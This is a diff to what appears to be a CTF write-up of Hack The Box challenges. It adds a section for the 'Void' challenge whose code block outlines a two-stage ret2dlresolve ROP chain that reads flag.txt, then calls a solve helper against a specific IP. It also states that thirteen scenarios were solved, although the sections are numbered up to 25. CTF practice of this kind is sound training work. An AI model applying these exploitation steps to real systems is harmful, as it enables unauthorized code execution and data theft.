@@ -310,6 +310,15 @@ r.sendline(payload)
 print(r.recvline_contains(b'HTB').decode())
 ```
 
+## 25. Void
+
+```python
+# Stage A: 64 filler + p64(STAGE) + csu read(0, STAGE, 0x2a8) + leave;ret
+# Stage B: fake Elf64_Sym/Elf64_Rela for open/read/write via PLT0 resolver,
+#          open("flag.txt"), read(fd, BUF, 0x60), write(1, BUF, 0x60)
+solve('154.57.164.71', port, fd=5)
+```
+
 ## Verification
 
 All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
